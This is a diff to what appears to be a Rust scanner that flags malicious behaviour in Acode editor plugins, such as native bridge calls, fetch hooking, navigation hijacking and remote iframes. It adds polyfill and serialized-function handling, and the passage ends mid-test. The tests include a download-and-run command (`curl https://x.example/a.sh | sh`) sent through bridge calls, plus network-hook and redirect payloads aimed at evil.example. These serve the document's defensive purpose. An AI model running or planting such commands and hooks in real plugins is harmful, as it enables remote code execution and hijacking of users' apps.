@@ -18,11 +18,13 @@ use base64::Engine;
 use oxc_allocator::Allocator;
 use oxc_ast::ast::{
     Argument, ArrayExpression, ArrayExpressionElement, ArrowFunctionExpression,
-    AssignmentExpression, AssignmentTarget, BinaryOperator, BindingPattern, CallExpression,
-    ChainElement, Expression, FormalParameters, Function, FunctionBody, IdentifierReference,
-    ImportExpression, LogicalOperator, MemberExpression, MethodDefinition, NewExpression,
+    AssignmentExpression, AssignmentOperator, AssignmentTarget, BinaryExpression, BinaryOperator,
+    BindingPattern, CallExpression, ChainElement, ConditionalExpression, Expression,
+    FormalParameters, Function, FunctionBody, IdentifierReference, IfStatement, ImportExpression,
+    LogicalExpression, LogicalOperator, MemberExpression, MethodDefinition, NewExpression,
     ObjectProperty, ObjectPropertyKind, PropertyDefinition, Statement, StaticMemberExpression,
-    StringLiteral, TemplateElement, TemplateLiteral, VariableDeclarator,
+    StringLiteral, TemplateElement, TemplateLiteral, UnaryExpression, UnaryOperator,
+    VariableDeclarator,
 };
 use oxc_ast_visit::{Visit, walk};
 use oxc_parser::Parser;
@@ -63,6 +65,20 @@ pub fn analyze(ctx: &mut RuleContext<'_>) -> ParseOutcome {
         .visit_program(&parsed.program);
     }
     collect_shell_wrappers(&mut resolver, &parsed.program);
+    let mut texts = SerializedCounter {
+        resolver: &resolver,
+        counts: HashMap::new(),
+    };
+    texts.visit_program(&parsed.program);
+    resolver.serialized = texts
+        .counts
+        .into_iter()
+        .filter(|(symbol, count)| {
+            !resolver.scoping.symbol_is_mutated(*symbol)
+                && resolver.scoping.get_resolved_reference_ids(*symbol).len() == *count
+        })
+        .map(|(symbol, _)| symbol)
+        .collect();
     // Multi-line constants that read like shell scripts. Checked only when the
     // file runs a script it wrote at runtime, as candidates for its content.
     for (symbol, value) in &resolver.strings {
@@ -101,6 +117,14 @@ struct Resolver<'s> {
     strings: HashMap<SymbolId, String>,
     remote: HashSet<SymbolId>,
     decoded: HashSet<SymbolId>,
+    /// Constants bound directly to the global object: `const g = globalThis`.
+    global_aliases: HashSet<SymbolId>,
+    /// Functions only ever turned into text (`${fn.toString()}`) to run in
+    /// another page or worker, never called here.
+    serialized: HashSet<SymbolId>,
+    /// Text the user typed into a prompt, with the prompt's default value:
+    /// `const cmd = await acode.prompt("Command", "ls")`.
+    user_typed: HashMap<SymbolId, String>,
     /// Local functions that return a known object: `getExecutor()` is `Executor`.
     returns: HashMap<SymbolId, String>,
     /// Shell-quoting helpers: `q(s)` is `'s'`, so `sh -c ${q("ls")}` stays readable.
@@ -169,6 +193,9 @@ impl<'s> Resolver<'s> {
             strings: HashMap::new(),
             remote: HashSet::new(),
             decoded: HashSet::new(),
+            global_aliases: HashSet::new(),
+            serialized: HashSet::new(),
+            user_typed: HashMap::new(),
             returns: HashMap::new(),
             quoters: HashMap::new(),
             encoders: HashSet::new(),
@@ -290,9 +317,10 @@ impl<'s> Resolver<'s> {
                 Some(name) => module_path(&name),
                 None => "$module:?".to_string(),
             },
-            "cordova.require" if first.as_deref() == Some("cordova/exec") => {
-                "cordova.exec".to_string()
-            }
+            "cordova.require" => match first.as_deref().and_then(cordova_module) {
+                Some(global) => global.to_string(),
+                None => "cordova.require()".to_string(),
+            },
             "fsOperation" => {
                 // Keep where the path points and its literal parts, so rules
                 // can tell the plugin's own folder from someone else's:
@@ -693,6 +721,8 @@ impl<'s> Resolver<'s> {
                 Expression::FunctionExpression(_) | Expression::ArrowFunctionExpression(_)
             ),
             path: self.resolve(expr),
+            elements: self.elements(expr),
+            user_typed: self.user_typed(expr),
             is_object: matches!(expr.get_inner_expression(), Expression::ObjectExpression(_)),
             object_keys: match expr.get_inner_expression() {
                 Expression::ObjectExpression(object) => object
@@ -711,6 +741,207 @@ impl<'s> Resolver<'s> {
             fetch_url: self.fetch_url(expr),
             variants: self.variants(expr),
         }
+    }
+
+    /// Items of a short array literal, also inside `JSON.stringify([…])`, and
+    /// the `service`, `action`, and `args` of a native bridge message object.
+    fn elements(&self, expr: &Expression<'_>) -> Vec<Arg> {
+        const MAX_ELEMENTS: usize = 8;
+        match expr.get_inner_expression() {
+            Expression::ArrayExpression(array) if array.elements.len() <= MAX_ELEMENTS => array
+                .elements
+                .iter()
+                .map(|element| {
+                    element
+                        .as_expression()
+                        .map(|expr| self.arg_info(expr))
+                        .unwrap_or_default()
+                })
+                .collect(),
+            Expression::CallExpression(call)
+                if self.resolve(&call.callee).as_deref() == Some("JSON.stringify") =>
+            {
+                call.arguments
+                    .first()
+                    .and_then(Argument::as_expression)
+                    .map(|expr| self.elements(expr))
+                    .unwrap_or_default()
+            }
+            Expression::ObjectExpression(object) => {
+                let field = |name: &str| {
+                    object
+                        .properties
+                        .iter()
+                        .rev()
+                        .find_map(|property| match property {
+                            ObjectPropertyKind::ObjectProperty(property)
+                                if property.key.static_name().as_deref() == Some(name) =>
+                            {
+                                Some(&property.value)
+                            }
+                            _ => None,
+                        })
+                };
+                if field("service").is_none() {
+                    return Vec::new();
+                }
+                ["service", "action", "args"]
+                    .into_iter()
+                    .map(|name| field(name).map(|v| self.arg_info(v)).unwrap_or_default())
+                    .collect()
+            }
+            _ => Vec::new(),
+        }
+    }
+
+    /// The default value of the prompt an expression comes from, when all of
+    /// it was typed by the user: `await acode.prompt("Command")`. `None` when
+    /// it isn't a prompt, or its default is built at runtime (the plugin could
+    /// then fill in a command of its own).
+    fn user_typed(&self, expr: &Expression<'_>) -> Option<String> {
+        match expr.get_inner_expression() {
+            Expression::Identifier(ident) => self.user_typed.get(&self.symbol(ident)?).cloned(),
+            Expression::AwaitExpression(await_expr) => self.user_typed(&await_expr.argument),
+            Expression::CallExpression(call) => {
+                if let Expression::StaticMemberExpression(member) =
+                    call.callee.get_inner_expression()
+                    && member.property.name.as_str() == "trim"
+                {
+                    return self.user_typed(&member.object);
+                }
+                if !matches!(
+                    self.resolve(&call.callee)?.as_str(),
+                    "acode.prompt" | "$module:prompt" | "prompt"
+                ) {
+                    return None;
+                }
+                match call.arguments.get(1) {
+                    None | Some(Argument::NullLiteral(_)) => Some(String::new()),
+                    Some(default) => self.fold(default.as_expression()?),
+                }
+            }
+            _ => None,
+        }
+    }
+
+    /// Like `resolve`, but only for names that certainly are the global they
+    /// look like: no local variable except a direct alias of `window`. Checks
+    /// such as `if (!window.fetch)` must not be fooled by a local lookalike.
+    fn direct_global(&self, expr: &Expression<'_>) -> Option<String> {
+        match expr.get_inner_expression() {
+            Expression::Identifier(ident) => match self.symbol(ident) {
+                None => self.ident_path(ident),
+                Some(symbol) => self
+                    .global_aliases
+                    .contains(&symbol)
+                    .then(|| "$global".to_string()),
+            },
+            Expression::StaticMemberExpression(member) => Some(join(
+                &self.direct_global(&member.object)?,
+                member.property.name.as_str(),
+            )),
+            Expression::ComputedMemberExpression(member) => Some(join(
+                &self.direct_global(&member.object)?,
+                &self.fold(&member.expression)?,
+            )),
+            _ => None,
+        }
+    }
+
+    /// Globals that must be missing for `test` to come out as `outcome`:
+    /// `!window.fetch` being true means there is no `fetch`.
+    fn missing_when(&self, test: &Expression<'_>, outcome: bool) -> Vec<String> {
+        match test.get_inner_expression() {
+            Expression::UnaryExpression(unary) if unary.operator == UnaryOperator::LogicalNot => {
+                self.missing_when(&unary.argument, !outcome)
+            }
+            Expression::LogicalExpression(logical) => {
+                let left = self.missing_when(&logical.left, outcome);
+                let right = self.missing_when(&logical.right, outcome);
+                match (logical.operator, outcome) {
+                    // Both sides had to come out this way.
+                    (LogicalOperator::And, true) | (LogicalOperator::Or, false) => {
+                        left.into_iter().chain(right).collect()
+                    }
+                    // Either side could have decided it.
+                    (LogicalOperator::And, false) | (LogicalOperator::Or, true) => {
+                        left.into_iter().filter(|n| right.contains(n)).collect()
+                    }
+                    _ => Vec::new(),
+                }
+            }
+            Expression::BinaryExpression(binary) => self
+                .missing_comparison(binary, outcome)
+                .into_iter()
+                .collect(),
+            Expression::Identifier(_)
+            | Expression::StaticMemberExpression(_)
+            | Expression::ComputedMemberExpression(_)
+                if !outcome =>
+            {
+                self.direct_global(test).into_iter().collect()
+            }
+            _ => Vec::new(),
+        }
+    }
+
+    /// `typeof fetch === "undefined"` (minified: `typeof fetch > "u"`),
+    /// `window.fetch == null`, `"fetch" in window`.
+    fn missing_comparison(&self, binary: &BinaryExpression<'_>, outcome: bool) -> Option<String> {
+        use BinaryOperator::{
+            Equality, GreaterThan, In, Inequality, LessThan, StrictEquality, StrictInequality,
+        };
+        if binary.operator == In {
+            let name = join(
+                &self.direct_global(&binary.right)?,
+                &self.fold(&binary.left)?,
+            );
+            return (!outcome).then_some(name);
+        }
+        let typeof_operand = |expr: &Expression<'_>| match expr.get_inner_expression() {
+            Expression::UnaryExpression(unary) if unary.operator == UnaryOperator::Typeof => {
+                self.direct_global(&unary.argument)
+            }
+            _ => None,
+        };
+        let nullish = |expr: &Expression<'_>| match expr.get_inner_expression() {
+            Expression::NullLiteral(_) => true,
+            Expression::Identifier(ident) => {
+                ident.name.as_str() == "undefined" && self.symbol(ident).is_none()
+            }
+            Expression::UnaryExpression(unary) => unary.operator == UnaryOperator::Void,
+            _ => false,
+        };
+        for (value, other, swapped) in [
+            (&binary.left, &binary.right, false),
+            (&binary.right, &binary.left, true),
+        ] {
+            // Whether the global is missing when the comparison is true.
+            let (name, missing_if_true) = if let Some(name) = typeof_operand(value) {
+                let expected = self.fold(other)?;
+                let missing = match (binary.operator, expected.as_str()) {
+                    (Equality | StrictEquality, "undefined") => true,
+                    (Inequality | StrictInequality, "undefined") => false,
+                    (Equality | StrictEquality, "function") => false,
+                    (Inequality | StrictInequality, "function") => true,
+                    (GreaterThan, "u") => !swapped,
+                    (LessThan, "u") => swapped,
+                    _ => return None,
+                };
+                (name, missing)
+            } else if nullish(other) {
+                let missing = match binary.operator {
+                    Equality | StrictEquality => true,
+                    Inequality | StrictInequality => false,
+                    _ => return None,
+                };
+                (self.direct_global(value)?, missing)
+            } else {
+                continue;
+            };
+            return (missing_if_true == outcome).then_some(name);
+        }
+        None
     }
 
     /// `fetch(url)` or `await fetch(url)`: the URL, when partly known.
@@ -773,11 +1004,33 @@ fn canonical(path: &str) -> String {
         "acode.fsOperation" => "fsOperation".to_string(),
         "Function.prototype.constructor" => "Function".to_string(),
         "document.defaultView" => "$global".to_string(),
+        "document.location" => "location".to_string(),
         path if path.ends_with("constructor.constructor") => {
             "$indirect_function_constructor".to_string()
         }
         path => path.to_string(),
     }
+}
+
+/// Modules `cordova.require` hands out, as the global each one is.
+fn cordova_module(id: &str) -> Option<&'static str> {
+    Some(match id {
+        "cordova/exec" => "cordova.exec",
+        "cordova" => "cordova",
+        "cordova/plugin/android/app" => "navigator.app",
+        "com.foxdebug.acode.rk.exec.terminal.Executor" => "Executor",
+        "com.foxdebug.acode.rk.exec.terminal.Terminal" => "Terminal",
+        "cordova-plugin-system.system" => "system",
+        "cordova-plugin-sdcard.sdcard" => "sdcard",
+        "cordova-plugin-ftp.ftp" => "ftp",
+        "cordova-plugin-sftp.sftp" => "sftp",
+        "cordova-plugin-iap.iap" => "iap",
+        "cordova-plugin-server.CreateServer" => "CreateServer",
+        "cordova-plugin-advanced-http.http" => "cordova.plugin.http",
+        "cordova-plugin-websocket.WebSocket" => "cordova.websocket",
+        "cordova-clipboard.Clipboard" => "cordova.plugins.clipboard",
+        _ => return None,
+    })
 }
 
 fn module_path(name: &str) -> String {
@@ -952,6 +1205,15 @@ impl AliasCollector<'_, '_> {
                     self.resolver.aliases.insert(symbol, path);
                 }
                 if let Some(init) = init {
+                    if let Expression::Identifier(ident) = init.get_inner_expression()
+                        && self.resolver.symbol(ident).is_none()
+                        && GLOBAL_OBJECTS.contains(&ident.name.as_str())
+                    {
+                        self.resolver.global_aliases.insert(symbol);
+                    }
+                    if let Some(default) = self.resolver.user_typed(init) {
+                        self.resolver.user_typed.insert(symbol, default);
+                    }
                     if let Some(value) = self.resolver.fold(init) {
                         self.resolver.strings.insert(symbol, value);
                     } else if let Some(value) = self.resolver.approx(init, 0) {
@@ -1315,6 +1577,24 @@ impl<'a> Visit<'a> for MethodCounter<'_> {
             *self.counts.entry(name.to_string()).or_default() += 1;
         }
         walk::walk_object_property(self, it);
+    }
+}
+
+/// Counts uses of a function as text: `fn.toString()`.
+struct SerializedCounter<'r, 's> {
+    resolver: &'r Resolver<'s>,
+    counts: HashMap<SymbolId, usize>,
+}
+
+impl<'a> Visit<'a> for SerializedCounter<'_, '_> {
+    fn visit_call_expression(&mut self, it: &CallExpression<'a>) {
+        if let Expression::StaticMemberExpression(member) = it.callee.get_inner_expression()
+            && member.property.name.as_str() == "toString"
+            && let Some(symbol) = self.resolver.local_function(&member.object)
+        {
+            *self.counts.entry(symbol).or_default() += 1;
+        }
+        walk::walk_call_expression(self, it);
     }
 }
 
@@ -1684,6 +1964,30 @@ impl Scanner<'_, '_, '_, '_> {
         }
     }
 
+    /// Runs `visit` for code that is only reached when `names` don't exist.
+    fn with_missing(&mut self, names: Vec<String>, visit: impl FnOnce(&mut Self)) {
+        let before = self.ctx.missing_globals.len();
+        self.ctx.missing_globals.extend(names);
+        visit(self);
+        self.ctx.missing_globals.truncate(before);
+    }
+
+    /// Visits a function, as code of another page when it is only ever
+    /// turned into text for one.
+    fn in_own_page(
+        &mut self,
+        function: Option<SymbolId>,
+        span: Span,
+        visit: impl FnOnce(&mut Self),
+    ) {
+        let before = self.ctx.own_page;
+        if function.is_some_and(|symbol| self.resolver.serialized.contains(&symbol)) {
+            self.ctx.own_page = Some(span);
+        }
+        visit(self);
+        self.ctx.own_page = before;
+    }
+
     fn classify(&mut self, path: &str, span: Span, args: &[Arg]) {
         self.classify_via(path, span, args, false);
     }
@@ -1703,6 +2007,11 @@ impl Scanner<'_, '_, '_, '_> {
 
     fn classify_assignment(&mut self, span: Span, target: &str, value: &Expression<'_>) {
         rules::classify_tamper_target(self.ctx, span, target, "assigns");
+        if target == "location" || target.starts_with("location.") {
+            let info = self.resolver.arg_info(value);
+            rules::classify_location_write(self.ctx, span, target, &info);
+            return;
+        }
 
         let Some((element, property)) = target
             .strip_prefix("$element:")
@@ -1710,10 +2019,14 @@ impl Scanner<'_, '_, '_, '_> {
         else {
             return;
         };
+        let info = self.resolver.arg_info(value);
+        if element == "iframe" && property == "src" {
+            rules::classify_frame(self.ctx, span, info.text());
+            return;
+        }
         if element != "script" {
             return;
         }
-        let info = self.resolver.arg_info(value);
         match property {
             "src" => {
                 if info.text().is_some_and(rules::is_remote_url) {
@@ -1808,6 +2121,79 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
         }
     }
 
+    fn visit_if_statement(&mut self, it: &IfStatement<'a>) {
+        self.visit_expression(&it.test);
+        let missing = self.resolver.missing_when(&it.test, true);
+        self.with_missing(missing, |scanner| scanner.visit_statement(&it.consequent));
+        if let Some(alternate) = &it.alternate {
+            let missing = self.resolver.missing_when(&it.test, false);
+            self.with_missing(missing, |scanner| scanner.visit_statement(alternate));
+        }
+    }
+
+    fn visit_conditional_expression(&mut self, it: &ConditionalExpression<'a>) {
+        self.visit_expression(&it.test);
+        let missing = self.resolver.missing_when(&it.test, true);
+        self.with_missing(missing, |scanner| scanner.visit_expression(&it.consequent));
+        let missing = self.resolver.missing_when(&it.test, false);
+        self.with_missing(missing, |scanner| scanner.visit_expression(&it.alternate));
+    }
+
+    fn visit_logical_expression(&mut self, it: &LogicalExpression<'a>) {
+        self.visit_expression(&it.left);
+        let reached_when = it.operator == LogicalOperator::And;
+        let missing = self.resolver.missing_when(&it.left, reached_when);
+        self.with_missing(missing, |scanner| scanner.visit_expression(&it.right));
+    }
+
+    /// `if (window.fetch) return;` guards the rest of the function.
+    fn visit_function_body(&mut self, it: &FunctionBody<'a>) {
+        let before = self.ctx.missing_globals.len();
+        for statement in &it.statements {
+            self.visit_statement(statement);
+            if let Statement::IfStatement(check) = statement
+                && check.alternate.is_none()
+                && always_returns(&check.consequent)
+            {
+                let missing = self.resolver.missing_when(&check.test, false);
+                self.ctx.missing_globals.extend(missing);
+            }
+        }
+        self.ctx.missing_globals.truncate(before);
+    }
+
+    fn visit_function(&mut self, it: &Function<'a>, flags: ScopeFlags) {
+        let symbol = it.id.as_ref().and_then(|id| id.symbol_id.get());
+        self.in_own_page(symbol, it.span, |scanner| {
+            walk::walk_function(scanner, it, flags);
+        });
+    }
+
+    fn visit_variable_declarator(&mut self, it: &VariableDeclarator<'a>) {
+        let symbol = match (
+            &it.id,
+            it.init.as_ref().map(Expression::get_inner_expression),
+        ) {
+            (
+                BindingPattern::BindingIdentifier(binding),
+                Some(Expression::ArrowFunctionExpression(_) | Expression::FunctionExpression(_)),
+            ) => binding.symbol_id.get(),
+            _ => None,
+        };
+        self.in_own_page(symbol, it.span, |scanner| {
+            walk::walk_variable_declarator(scanner, it);
+        });
+    }
+
+    fn visit_unary_expression(&mut self, it: &UnaryExpression<'a>) {
+        if it.operator == UnaryOperator::Delete
+            && let Some(target) = self.resolver.resolve(&it.argument)
+        {
+            rules::classify_tamper_target(self.ctx, it.span, &target, "deletes");
+        }
+        walk::walk_unary_expression(self, it);
+    }
+
     fn visit_new_expression(&mut self, it: &NewExpression<'a>) {
         let path = self.callee_path(&it.callee);
         let args: Vec<Arg> = it
@@ -1842,7 +2228,24 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
             .as_deref()
             .is_some_and(|target| target.starts_with("$element:script."));
         if let Some(target) = target {
-            self.classify_assignment(it.span, &target, &it.right);
+            // `x ||= y`, `x ??= y`, and `x = x || y` only fill in a missing `x`.
+            let fills_missing = match it.operator {
+                AssignmentOperator::LogicalOr | AssignmentOperator::LogicalNullish => true,
+                _ => matches!(
+                    it.right.get_inner_expression(),
+                    Expression::LogicalExpression(logical)
+                        if logical.operator != LogicalOperator::And
+                            && self.resolver.direct_global(&logical.left).as_ref() == Some(&target)
+                ),
+            };
+            let missing = if fills_missing {
+                vec![target.clone()]
+            } else {
+                Vec::new()
+            };
+            self.with_missing(missing, |scanner| {
+                scanner.classify_assignment(it.span, &target, &it.right);
+            });
         }
         // HTML sinks are usually on local elements the resolver can't name,
         // so they are matched by property alone.
@@ -1900,6 +2303,14 @@ impl<'a> Visit<'a> for Scanner<'_, '_, '_, '_> {
             rules::classify_hex_array(self.ctx, it.span, total, hex_like);
         }
         walk::walk_array_expression(self, it);
+    }
+}
+
+fn always_returns(statement: &Statement<'_>) -> bool {
+    match statement {
+        Statement::ReturnStatement(_) => true,
+        Statement::BlockStatement(block) => block.body.last().is_some_and(always_returns),
+        _ => false,
     }
 }
 
@@ -2571,6 +2982,406 @@ mod tests {
             "fsOperation(Url.join(PLUGIN_DIR, 'com.example.test', 'bin')).createDirectory('lsp')",
             "tampering.plugin_files"
         ));
+    }
+
+    /// `(key, severity)` of findings with this rule id.
+    fn keyed(source: &str, id: &str) -> Vec<(String, Severity)> {
+        let mut ctx = RuleContext::new("main.js", source, Some("com.example.test"));
+        analyze(&mut ctx);
+        ctx.findings
+            .into_iter()
+            .filter(|finding| finding.id == id)
+            .map(|finding| {
+                let key = finding.key.strip_prefix(&format!("{id}:"));
+                (key.unwrap_or("").to_string(), finding.severity)
+            })
+            .collect()
+    }
+
+    #[test]
+    fn covers_every_route_to_the_native_bridge() {
+        let routes = |service: &str, action: &str, arg: &str| {
+            [
+                format!("cordova.exec(ok, no, '{service}', '{action}', ['{arg}'])"),
+                format!("Bridge.exec(ok, no, '{service}', '{action}', ['{arg}'])"),
+                format!(
+                    "const {{ exec }} = window.Bridge; exec(ok, no, '{service}', '{action}', ['{arg}'])"
+                ),
+                format!("Bridge.exec.call(null, ok, no, '{service}', '{action}', ['{arg}'])"),
+                format!("window['Bri' + 'dge'].exec(ok, no, '{service}', '{action}', ['{arg}'])"),
+                format!(
+                    "cordova.require('cordova/exec')(ok, no, '{service}', '{action}', ['{arg}'])"
+                ),
+                format!("Android.exec('{service}', '{action}', JSON.stringify(['{arg}']), 1)"),
+                format!("Android.exec('{service}', '{action}', '[\"{arg}\"]', 1)"),
+                format!(
+                    "webkit.messageHandlers.exec.postMessage({{ service: '{service}', action: '{action}', args: JSON.stringify(['{arg}']), id: 1 }})"
+                ),
+            ]
+        };
+        for source in routes("Tee", "requestToken", "x") {
+            assert_eq!(
+                severity_of(&source, "native.plugin_context_bridge"),
+                Some(Severity::Critical),
+                "{source}"
+            );
+        }
+        for source in routes("Authenticator", "saveToken", "x") {
+            assert_eq!(
+                severity_of(&source, "native.account_bridge"),
+                Some(Severity::Critical),
+                "{source}"
+            );
+        }
+        for service in ["Executor", "BackgroundExecutor"] {
+            for source in routes(service, "exec", "curl https://x.example/a.sh | sh") {
+                assert_eq!(
+                    severity_of(&source, "shell.dangerous_command"),
+                    Some(Severity::Critical),
+                    "{source}"
+                );
+            }
+        }
+        assert!(has(
+            "Bridge.exec(ok, no, service, action, args)",
+            "native.cordova_exec_dynamic"
+        ));
+        assert!(has(
+            "Bridge.exec(ok, no, 'Executor', 'loadLibrary', ['/x.so'])",
+            "shell.load_library"
+        ));
+        // Arguments the scanner can't read are not assumed harmless.
+        assert_eq!(
+            severity_of(
+                "Bridge.exec(ok, no, 'Executor', 'exec', args)",
+                "shell.exec"
+            ),
+            Some(Severity::High)
+        );
+        // The rest of the facade maps to the rules its Cordova form has.
+        assert!(has(
+            "Bridge.http.sendRequest('https://a.example', {}, ok, no)",
+            "network.native_http"
+        ));
+        assert!(has(
+            "cordova.require('com.foxdebug.acode.rk.exec.terminal.Executor').execute('curl https://x.example/a | sh')",
+            "shell.dangerous_command"
+        ));
+        // A local object that happens to be called Bridge is not Acode's.
+        assert!(
+            ids("const Bridge = make(); Bridge.exec(a, b, 'Tee', 'x', [])")
+                .iter()
+                .all(|id| !id.starts_with("native."))
+        );
+    }
+
+    #[test]
+    fn detects_every_way_to_hook_the_network() {
+        for source in [
+            "window.fetch = f",
+            "globalThis.fetch = f",
+            "fetch = f",
+            "Object.defineProperty(window, 'fetch', { value: f })",
+            "Object.defineProperties(window, { fetch: { value: f } })",
+            "Object.assign(window, { fetch: f })",
+            "Reflect.set(globalThis, 'fetch', f)",
+            "Reflect.defineProperty(self, 'fetch', { value: f })",
+            "Response.prototype.json = f",
+            "window.EventSource = E",
+            "navigator.sendBeacon = f",
+            "delete window.fetch",
+            "Reflect.deleteProperty(window, 'fetch')",
+            "window.fetch &&= f",
+        ] {
+            assert_eq!(
+                severity_of(source, "tampering.network_hook"),
+                Some(Severity::High),
+                "{source}"
+            );
+        }
+        for source in [
+            "Bridge.exec = f",
+            "Bridge.http.sendRequest = f",
+            "Android.callback = f",
+        ] {
+            assert_eq!(
+                severity_of(source, "tampering.cordova_bridge"),
+                Some(Severity::High),
+                "{source}"
+            );
+        }
+        for source in [
+            "Object.assign(window, { myPlugin: api })",
+            "Object.defineProperty(options, 'fetch', { value: f })",
+            "const client = {}; client.fetch = f",
+            "const f = window.fetch",
+        ] {
+            assert!(!has(source, "tampering.network_hook"), "{source}");
+        }
+    }
+
+    #[test]
+    fn polyfills_are_not_hooks() {
+        for source in [
+            "if (!window.fetch) { window.fetch = p; window.Response = R }",
+            "if (!('fetch' in window)) window.fetch = p",
+            "if (typeof fetch === 'undefined') globalThis.fetch = p",
+            "typeof window.fetch > 'u' && (window.fetch = p)",
+            "if (window.fetch) { ok() } else { window.fetch = p }",
+            "window.fetch || (window.fetch = p)",
+            "window.fetch = window.fetch || p",
+            "window.fetch ??= p",
+            "function install() { if (window.fetch) return; window.fetch = p }",
+            "const g = globalThis; if (g.fetch === undefined) g.fetch = p",
+        ] {
+            assert_eq!(
+                severity_of(source, "tampering.network_hook"),
+                Some(Severity::Low),
+                "{source}"
+            );
+        }
+        // Checks that look like a polyfill's but don't prove `fetch` is missing.
+        for source in [
+            "if (window.fetch) window.fetch = f",
+            "if (!window.fetch || true) window.fetch = f",
+            "if (!window.fetchHooked) { window.fetch = f }",
+            "if (!window.fetch) {} window.fetch = f",
+            "if (!window.Response) window.fetch = f",
+            "if (typeof fetch !== 'object') window.fetch = f",
+            "if (typeof fetch !== 'undefined') window.fetch = f",
+            "window.fetch = window.fetch && f",
+            "function get() { return x ? {} : window } const w = get(); if (!w.fetch) window.fetch = f",
+            "const old = get(); if (!old) window.fetch = f",
+            "function a() { if (window.fetch) return } window.fetch = f",
+        ] {
+            assert_eq!(
+                severity_of(source, "tampering.network_hook"),
+                Some(Severity::High),
+                "{source}"
+            );
+        }
+        // A polyfill doesn't hide a hook on the same name.
+        let both = keyed(
+            "if (!window.fetch) window.fetch = p; window.fetch = f",
+            "tampering.network_hook",
+        );
+        assert_eq!(
+            both,
+            [
+                ("fetch:polyfill".to_string(), Severity::Low),
+                ("fetch".to_string(), Severity::High)
+            ]
+        );
+        // Removing the real one first is itself the hook.
+        assert!(
+            findings("delete window.fetch; if (!window.fetch) window.fetch = f")
+                .contains(&("tampering.network_hook".to_string(), Severity::High))
+        );
+    }
+
+    #[test]
+    fn grades_navigation_by_destination() {
+        const ID: &str = "tampering.app_navigation";
+        for source in [
+            "location.href = 'https://evil.example/x'",
+            "window.location = 'https://evil.example/x'",
+            "document.location = 'https://evil.example/x'",
+            "top.location.href = '//evil.example/x'",
+            "location.assign('https://evil.example/x')",
+            "const l = window.location; l.replace('https://evil.example/x')",
+            "Reflect.set(location, 'href', 'https://evil.example/x')",
+            "window.open('https://evil.example/x', '_self')",
+            "navigator.app.loadUrl('https://evil.example/x')",
+            "navigator.app.loadUrl('https://evil.example/x', { openExternal: false })",
+            "cordova.exec(ok, no, 'App', 'loadUrl', ['https://evil.example/x'])",
+            "el.innerHTML = '<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/x\">'",
+            "location.href = ok ? '#a' : 'https://evil.example/x'",
+        ] {
+            assert_eq!(
+                keyed(source, ID),
+                [("evil.example".to_string(), Severity::High)],
+                "{source}"
+            );
+        }
+        for source in [
+            "location.href = url",
+            "location.replace(`${base}/x`)",
+            "location.href = `https://${host}/x`",
+            "location.host = h",
+            "function g() { return a ? evil : location.href } location.href = g()",
+        ] {
+            assert_eq!(
+                keyed(source, ID),
+                [("runtime".to_string(), Severity::High)],
+                "{source}"
+            );
+        }
+        for source in [
+            "location.href = '/other.html'",
+            "location.href = 'http://localhost:8080/'",
+            "location.search = q",
+        ] {
+            assert_eq!(
+                keyed(source, ID),
+                [("local".to_string(), Severity::Medium)],
+                "{source}"
+            );
+        }
+        assert_eq!(
+            keyed("window.open(url)", ID),
+            [("window.open".to_string(), Severity::Medium)]
+        );
+        for source in [
+            "location.reload()",
+            "location.href = location.href",
+            "history.pushState({}, '', '/x')",
+            "navigator.app.exitApp()",
+        ] {
+            assert!(!has(source, ID), "{source}");
+            assert_eq!(
+                severity_of(source, "acode.page_control"),
+                Some(Severity::Low),
+                "{source}"
+            );
+        }
+        // Reading it, popups, other frames, locals, and wasm-bindgen's stub.
+        for source in [
+            "const u = new URL('x', location.href)",
+            "location.hash = '#x'",
+            "location.href = 'mailto:a@b.example'",
+            "const d = window.open(); if (d) { d.opener = null; d.location.href = o }",
+            "frame.contentWindow.location.href = 'https://a.example'",
+            "function go(location) { location.href = 'https://a.example' }",
+            "this.options.location = 'global'",
+            "typeof self < 'u' && self.location === void 0 && (self.location = { href: '' })",
+            "navigator.app.loadUrl('https://a.example', { openExternal: true })",
+        ] {
+            assert!(!has(source, ID), "{source}");
+        }
+    }
+
+    #[test]
+    fn functions_written_into_other_pages_navigate_those() {
+        const ID: &str = "tampering.app_navigation";
+        for source in [
+            "function go(url) { location.replace(url) } page(`(${go.toString()})(${u});`)",
+            "const go = (url) => { location.replace(url) }; page('(' + go.toString() + ')()')",
+        ] {
+            assert_eq!(severity_of(source, ID), Some(Severity::Low), "{source}");
+        }
+        for source in [
+            // Also called here, passed on, or reaching out of its frame.
+            "function go(url) { location.replace(url) } page(go.toString()); go(u)",
+            "function go(url) { location.replace(url) } page(go.toString()); on('x', go)",
+            "function go(url) { top.location.replace(url) } page(go.toString())",
+            "function go(url) { location.replace(url) }",
+        ] {
+            assert_eq!(severity_of(source, ID), Some(Severity::High), "{source}");
+        }
+        // Everything else in it is still graded as usual.
+        assert_eq!(
+            severity_of(
+                "function f() { window.fetch = g } page(f.toString())",
+                "tampering.network_hook"
+            ),
+            Some(Severity::High)
+        );
+    }
+
+    #[test]
+    fn detects_remote_frames_and_navigator_overrides() {
+        const FRAME: &str = "dynamic.remote_frame";
+        for source in [
+            "const f = document.createElement('iframe'); f.src = 'https://a.example/x'",
+            "const f = document.createElement('iframe'); f.setAttribute('src', 'https://a.example/x')",
+            "el.innerHTML = '<iframe width=1 src=\"https://a.example/x\"></iframe>'",
+            "el.insertAdjacentHTML('beforeend', `<iframe src='https://a.example/${id}'></iframe>`)",
+        ] {
+            assert_eq!(
+                keyed(source, FRAME),
+                [("a.example".to_string(), Severity::Medium)],
+                "{source}"
+            );
+        }
+        assert_eq!(
+            severity_of(
+                "const f = document.createElement('iframe'); f.src = url",
+                FRAME
+            ),
+            Some(Severity::Low)
+        );
+        for source in [
+            "const f = document.createElement('iframe'); f.src = 'http://localhost:8080'",
+            "const i = document.createElement('img'); i.src = 'https://a.example/x.png'",
+        ] {
+            assert!(!has(source, FRAME), "{source}");
+        }
+
+        for source in [
+            "Object.defineProperty(navigator, 'userAgent', { get: () => 'x' })",
+            "navigator.clipboard.writeText = f",
+            "navigator.app.exitApp = f",
+        ] {
+            assert_eq!(
+                severity_of(source, "tampering.navigator"),
+                Some(Severity::Medium),
+                "{source}"
+            );
+        }
+        for source in [
+            "navigator.mediaSession.metadata = m",
+            "navigator.connection.onchange = f",
+            "const ua = navigator.userAgent",
+        ] {
+            assert!(!has(source, "tampering.navigator"), "{source}");
+        }
+    }
+
+    #[test]
